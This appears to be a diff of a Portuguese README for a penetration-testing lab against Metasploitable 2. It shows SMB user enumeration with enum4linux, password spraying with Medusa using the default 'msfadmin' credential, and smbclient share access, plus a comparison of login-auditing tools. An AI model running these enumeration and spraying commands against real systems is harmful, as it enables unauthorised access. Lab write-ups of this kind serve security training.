@@ -307,15 +307,13 @@ enum4linux -U 192.168.56.101 \
   | grep 'user:' \
   | cut -d'[' -f2 | cut -d']' -f1 \
   > wordlists/smb_users.txt
-
+cat wordlists/smb_users.txt
 # (Alternativa com saída estruturada)
 # enum4linux-ng -A 192.168.56.101 -oJ logs/smb_enum
 ```
 
-- **Quantidade de usuários enumerados:** `<QUANTIDADE>`
+- **Quantidade de usuários enumerados:** `35 usuários`
 - **Arquivo gerado:** [`wordlists/smb_users.txt`](./wordlists/smb_users.txt)
-
-> **Dica de compatibilidade em laboratório:** versões recentes do Kali Linux desabilitam SMBv1 por padrão, enquanto o Metasploitable 2 executa Samba antigo (SMBv1/NT1). Caso enfrente erros de negociação ao usar clientes SMB modernos, documente aqui o ajuste de compatibilidade aplicado no cliente.
 
 ### Etapa 4.2 — Execução do Password Spraying
 
@@ -329,12 +327,9 @@ medusa -h 192.168.56.101 \
        -p 'msfadmin' \
        -M smbnt -t 1 \
        -O logs/smb_spraying.log
-
-# (Opcional) Testar um pequeno conjunto de senhas mantendo a lógica de spraying
-# medusa -h 192.168.56.101 -U wordlists/smb_users.txt -P wordlists/passwords.txt -M smbnt -t 1 -O logs/smb_spraying.log
 ```
 
-### Validação de Acesso SMB
+### 4.3 - Validação de Acesso SMB
 
 ```bash
 # Listar os compartilhamentos disponíveis com a credencial validada
@@ -343,22 +338,15 @@ smbclient -L //192.168.56.101/ -U msfadmin
 # Conectar a um compartilhamento e navegar (ex.: tmp)
 smbclient //192.168.56.101/tmp -U msfadmin
 # smb: \> ls
-
-# Dica de compatibilidade (SMBv1/NT1 do Metasploitable 2 no Kali atual):
-# smbclient -L //192.168.56.101/ -U msfadmin --option='client min protocol=NT1'
 ```
-
-- **Contas validadas no lab:** `<LISTAR_CONTAS>`
-- **Compartilhamentos observados:** `<LISTAR_SHARES>`
 
 ### Evidências
 
-> `![Enumeração de usuários SMB](./images/08-smb-enumeracao.png)`
->
-> `![Password Spraying SMB com Medusa](./images/09-smb-spraying.png)`
->
-> `![Validação de acesso SMB](./images/10-smb-validacao.png)`
+![Enumeração de usuários SMB](./images/08-smb-enumeracao.png)
 
+![Password Spraying SMB com Medusa](./images/09-smb-spraying.png)
+>
+![Validação de acesso SMB](./images/10-smb-validacao.png)
 ---
 
 ## Comparativo de Ferramentas Utilizadas
@@ -371,11 +359,7 @@ Além do **Medusa** (ferramenta central do desafio), o projeto contempla ferrame
 | **Medusa** | Auditoria de Login | Arquitetura modular em paralelo baseada em threads, logs organizados, bom controle de execução | Testes em **FTP** (`ftp`), **DVWA** (`web-form`) e **SMB** (`smbnt`) | Permite inspecionar opções por módulo (`-q`) |
 | **Hydra** | Auditoria de Login | Suporte muito amplo a protocolos e sintaxe popular para formulários web | Comparativo de velocidade, flexibilidade e sintaxe frente ao Medusa | Excelente alternativa quando um módulo específico não existe no Medusa |
 | **Enum4linux / enum4linux-ng** | Enumeração SMB | Automatiza consultas NetBIOS/RPC/SMB para listar usuários, grupos e políticas | Levantamento da lista de usuários antes do *Password Spraying* | `enum4linux-ng` oferece saída estruturada (JSON/YAML) |
-| **NetExec (`nxc`)** | Auditoria SMB / AD | Sucessor mantido do CrackMapExec; otimizado para redes corporativas e validação de compartilhamentos | Comparativo moderno para enumeração e testes controlados em SMB | Muito utilizado em ambientes Windows/Active Directory reais |
 
-### Notas do Meu Teste Comparativo
-
-> **[PREENCHER]** Registre aqui suas impressões reais após rodar os testes (ex.: tempo de execução entre Medusa e Hydra, facilidade de configurar cabeçalhos/cookies no formulário web, diferenças na saída do `enum4linux` vs `nxc`).
 
 ---
 
